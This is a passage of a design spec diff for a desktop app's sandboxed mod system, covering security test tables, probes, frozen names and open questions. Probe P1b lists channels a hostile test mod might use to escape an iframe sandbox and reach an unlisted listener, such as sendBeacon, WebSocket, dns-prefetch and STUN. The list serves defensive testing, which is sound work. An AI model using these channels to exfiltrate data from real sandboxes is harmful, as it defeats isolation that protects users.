+| S-1 | unit (Rust) | The manifest validation, one case for each rule of the contract section 2; `check` gives the exit status 0, 1, 2 | A validator that accepts a reserved capability such as `terminal:write` |
+| S-2 | unit (Rust) | The scheme handler: `..`, an absolute path and a symbolic link out of the folder get 403; a mod that is off gets 403; a mod whose folder hash is not the approved hash gets 403; each response has the CSP and the `Access-Control-Allow-Origin` header | A handler that serves a mod that is off |
+| S-3 | unit (Rust) | The state table of the contract section 3, one case for each row | A file change with a new capability and `keep_on` true that stays enabled |
+| S-4 | app | The hostile test mod tries each item of the list of P1b. The listener that is not listed gets no request. This is P1b as a permanent test. A control run with the control off must show the request | A build with no `frame-src` in the CSP of the main window (if N1 is the control that P1b proved) |
+| S-5 | mock e2e | Two test mods; a file change of the first reloads its frame only (each frame keeps a random token from its load, as in the browser check (c) of P3, `.swarm/reports/T-7.md`) | A host that reloads each frame on `mods-changed` |
+| S-6 | mock e2e | A conformance mod calls each read member of the SDK; the test compares the KEY SET and the values of each result with its type in the contract 5.1 and with the data of the mock floor | A member that returns an internal view with more fields than its type |
+| S-7 | unit | The generated `tower.d.ts` is equal to the types of the contract 5.1 and 5.2 | A member in the SDK that is not in the contract |
+| S-8 | mock e2e | A frame that navigates (a second `load` that the host did not start): the broker stops for it and the slot shows the card "stopped" | A broker that keeps the answers going after a navigation |
+| S-9 | unit | Each frame that the host makes has the `sandbox` attribute with exactly the token `allow-scripts` | A frame with `allow-same-origin`, `allow-popups` or `allow-top-navigation` |
+| S-10 | unit | The broker drops a message whose `event.source` is not a frame that it made for that panel instance (the window itself, a frame of another mod) | A broker that accepts a message from `window` or from the frame of another mod |
+| S-11 | unit | A storage call from the frame of mod A goes to the storage of A only; the broker sets the mod id | A storage call of mod A that reads the storage of mod B |
+| S-12 | unit | An event of another floor or another floor's session never reaches a subscription | A topic that forwards `session-changed` of each known floor |
+| S-13 | unit (Rust) | `layout_delete` and `theme_delete` refuse a built-in name, a name with `..` or `/`, and delete only in the user folder; `mod_remove` likewise | A delete that accepts `default` or `../x` |
+| S-14 | unit | `plain()` refuses each value of K-2; a refused value gives the frame `failed` with the fixed text | A `plain()` that converts |
+
+**V1-M4, mods that act.** Acceptance: design note 10, M4, steps 1 to 5.
+
+| Test | Level | Proves | Must go red on |
+|---|---|---|---|
+| W-1 | unit | Each write method calls exactly the command of the table of the contract 5.3, with the arguments of the mod and nothing more | `sessions.start` that passes a text as `firstMessage` |
+| W-2 | unit (Rust) | The `connect-src` of a mod comes from the approved capabilities | A header that is built from the manifest of a mod that waits for a review |
+| W-3 | unit (Rust) | An update that adds `sessions:control` turns the mod off; one that removes a capability keeps it on | The opposite |
+| W-4 | mock e2e | `floors.open` with a path that is not in `floors.list()` is refused | A broker that passes each path to `floor_open` |
+| W-5 | app | With `net:127.0.0.1:<p>`, a `fetch` to that listener works and a `fetch` to another port does not (the check (d) of P1) | A CSP with `connect-src *` |
+
+### 11.10 Probes that are still necessary
+
+The tech lead describes them. The project manager gives them to `senior-engineer` or `frontend-engineer`.
+
+**P1b — navigation of a frame, and the CSP of the main window. Before V1-M3.** Use the harness of P1 (`probes/p1/` in the worktree of T-5; the real binary under Xvfb; the frame with `sandbox="allow-scripts"` and the strict mod CSP of the contract 6.2; a listener that is not listed).
+
+1. The instrument check: with no control, the listener gets the request of `location.href` (this is the result of P1).
+2. Control N1 alone: add `frame-src <scheme>:` to the CSP of the main window. Control N2 alone: the global allow list of 11.6 in a navigation handler. The handler gets the URL only (VERIFIED, wry `webkitgtk/mod.rs:560-588`); find by a run if WebKitGTK raises `NavigationAction` for a subframe.
+3. For each control, the frame tries each item, one at a time: `location.href`, `location.replace`, a `<meta http-equiv="refresh">` that the script adds, a click on `<a href>`, a click on `<a target="_top">`, a form submit, `window.open`, a nested `<iframe src>`, `navigator.sendBeacon`, `new WebSocket`, `<link rel="prefetch">`, `<link rel="preconnect">`, `<link rel="dns-prefetch">`, `<a ping>`, an inline style with `background: url(...)`, `<video src>`, and `RTCPeerConnection` with a STUN address (if the API exists in the frame).
+4. Report for each item and each control: did the listener get a request. For `dns-prefetch`, say if the check can see a DNS query; if not, write NOT TRACED (it then counts as "reaches the listener").
+5. The CSP candidate of 11.6 on the main window: the app starts, a floor opens, a session starts and its terminal works, a floor logo shows, the mock page works, and `pnpm tauri dev` works (say which CSP the dev mode needs). Also: the path sources of the mod CSP (contract 6.2) stop mod A from loading a script of mod B.
+
+Pass: with N1 or N2, the listener gets no request for EACH item of step 3 (an item that the check cannot see counts as a request), and step 5 works. With a pass for the navigations only, V1-M3 ships with the fallback texts of 11.6; each item that still reaches the listener is listed for the gate of V1-M3.
+
+**P2b — the terminal and the drag in the real window. Before the acceptance of V1-M1.** P2 ran in Chromium only. In the real app on Linux (WebKitGTK), with the layout host of V1-M1 and a real Claude or Codex session:
+
+1. Switch the layout and move a panel 3 times. The session keeps running. The text and the scroll position of the terminal are the same. `session_attach` ran 1 time.
+2. After the edit mode ends, the keyboard focus is in the terminal (rule of `ui/src/lib/focus.ts`).
+3. Put the terminal in a tab that is not active, then make it active. The size that the CLI gets is the size of the slot, and no size of about 11 x 7 was sent (`pty_resize`).
+4. With a real mouse: drag a panel over a mod frame (from V1-M3; in V1-M1, over a test frame) and drop it. Drag a resize handle over the frame. The drag follows the pointer and ends at the release.
+5. Select text in the terminal, then resize a neighbour panel. Say if the selection stays (P2: NOT TRACED).
+
+**P7 — a second control between a mod and the commands. Before V1-M4.** DECISION (operator, 2026-11-24): V1-M4 gives mods rights that act (`tasks:write`, `sessions:control`), so one control (the invoke key) is not sufficient there. Use the harness of P1 and the hostile test mod of K-1.
+
+1. Candidate A, the isolation pattern of Tauri (`app.security.pattern = "isolation"`): it encrypts each IPC payload with a key that only an isolation frame has (`T-5.md` section 6, NOT TRACED). Check: with the invoke key leaked to the mod frame (the "leak" run of P1), does a raw message of the mod frame still fail?
+2. Candidate B, a separate webview for the mod frames, with a capability (ACL) that permits no app command for that webview (P1 showed that an ACL applies to a whole webview, not to a frame). Check: the same leak run; and that `postMessage` between the two webviews, or another channel, carries the broker messages.
+3. For each candidate: the cost (start time, memory, the work of the broker), and what breaks in the app today.
+
+Pass: one candidate stops the leak run with no loss of the main window commands. Without a pass, V1-M4 does not ship rights that act; it goes back to its own gate.
+
+### 11.11 Costly to reverse: the names that freeze
+
+Each row freezes when its milestone ships. After that, a change breaks the files that people shared. The exact lists are the `FROZEN` blocks of the contract.
+
+| Freezes at | Names |
+|---|---|
+| V1-M1 | The user folder `~/.config/agent-tower/` and its sub-folders `layouts/`, `builtin/`, `errors/`. The layout format number `layout: 1`. The node types `row`, `column`, `stack`, `panel`, and the leaf `{"core": "terminal"}`. The fields `name`, `title`, `theme`, `requires`, `root`, `children`, `size` (`px`, `weight`), `min`, `max`, `active`, `collapsed`, `panel`, `props`, `id`. The 8 built-in panel ids `builtin/office-header`, `builtin/agents`, `builtin/team-activity`, `builtin/building`, `builtin/floors`, `builtin/office-room`, `builtin/hierarchy`, `builtin/task-board`. The built-in layout names `default` and `focus` |
+| V1-M2 | The token prefix `--tower-` and the token names of the contract 8.3 (54 names). The form of a theme file (`:root` with tokens). `themes/`, `user.css`, `tokens.css`. The option `--safe`. The built-in theme names `night` and `pixel` |
+| V1-M3 | The install prompt text and `AGENTS.md` at its path. `mods/`, `mod.json` and its fields `id`, `name`, `version`, `api`, `description`, `source`, `panels` (`id`, `title`, `icon`, `entry`, `min`, `single`, `place`), `capabilities`. `api: 1`. The capability `floor:read`. The SDK object `tower`, its address `/@tower/v1/`, the file `tower.d.ts`, the members and types marked M3 in the contract 5. The wire message types `hello`, `init`, `call`, `result`, `sub`, `unsub`, `event`. The error codes. The sub-command `check`, its exit status and its two result lines. The isolation model itself: each mod is written for a sandboxed frame with no inline script |
+| V1-M4 | The capabilities `tasks:write`, `sessions:control`, `attention:write`, `floor:control`, and the form `net:<host>`. The SDK members marked M4 |
+
+Cheap to reverse: the code of the layout host, the watcher, the split of the built-in panels, each screen of the design note, the limits (sizes, counts, rates), the commands of the contract section 9 (they are internal to the app).
+
+### 11.12 Answers to the open questions of the probes
+
+The report `.swarm/reports/T-4.md` (the summary of P1 to P4) has 7 questions for this spec.
+
+| # | Question | Answer |
+|---|---|---|
+| 1 | Which control stops a frame that navigates itself? | Not proven. 11.6 names the controls N1 to N4, and probe P1b (11.10) must pass before V1-M3. 11.6 says what V1-M3 ships if it fails. DECISION (operator, 2026-11-24): if P1b fails, V1-M3 ships with the fallback texts. |
+| 2 | Is the rule "the main window never gives the key to a frame" sufficient, or is the isolation pattern of Tauri necessary? | The rule, with K1 to K8 and the tests K-1 to K-4 and S-9 to S-14, is the control of V1-M3. DECISION (operator, 2026-11-24): one control is sufficient for V1-M3 (read-only mods), with these rules and tests. A second control must be probed before V1-M4 (probe P7, 11.10). |
+| 3 | Floating panels or pop-out windows in V1? | No (V12). |
+| 4 | Where is the rule that a hidden terminal keeps its last box? | 11.4, item 5, and the contract 6.1. Test L-6 covers a frame; P2b step 3 covers the terminal in the real window. |
+| 5 | The payload of `mods-changed`? | The contract, section 9: a list of items, each with `kind`, `id`, `change` (`added`, `changed`, `removed`), `by_app`, `valid`, `error`, and for a mod `capabilities_changed`. |
+| 6 | Do `layouts/` and `themes/` need their own watcher probe? | No. P3 proved the crate, the `Access` filter and the debounce on a folder tree. A layout and a theme are one file each, in the same watch. The item of the debounce is the file, not a folder. Test T-6 gets one case for a layout file and one for a theme file (a save by temp file and rename gives 1 event). |
+| 7 | After a move, does the terminal get the focus back, also when the operator dragged another panel? | Agreed with Ines (design note 5.2): when the edit mode ends, the keyboard focus goes back to the terminal, if the rule `mayFocusTerminal` permits it (`ui/src/lib/focus.ts:33`). It does not depend on which panel moved. During the mode the terminal is inert and has no focus. With the overlay layer the terminal node does not move, so a layout switch out of the edit mode does not take the focus; if it does in WebKitGTK, the same rule applies (P2b step 2). |
+
+### 11.13 Later options, recorded and not designed
+
+- A "trusted mod" class with no sandbox, as Herdr has (V4). The two example mods that the operator named run programs; a V1.0 mod cannot do what they do.
+- A mod with no panel (a background mod).
+- `terminal:read`, `terminal:write`, `messages:send`, `employees:write`, file access, programs.
+- Keys that a mod sets. Items that a mod adds to the app bar.
+- A second control next to the invoke key: the isolation pattern of Tauri, or a separate webview for mods (risk 9). Not a later option any more: probe P7 (11.10) must give a result before V1-M4.
+- Art packs (V11). A token editor (design note 7.7). A gallery of mods.
+- macOS and Windows (V13).
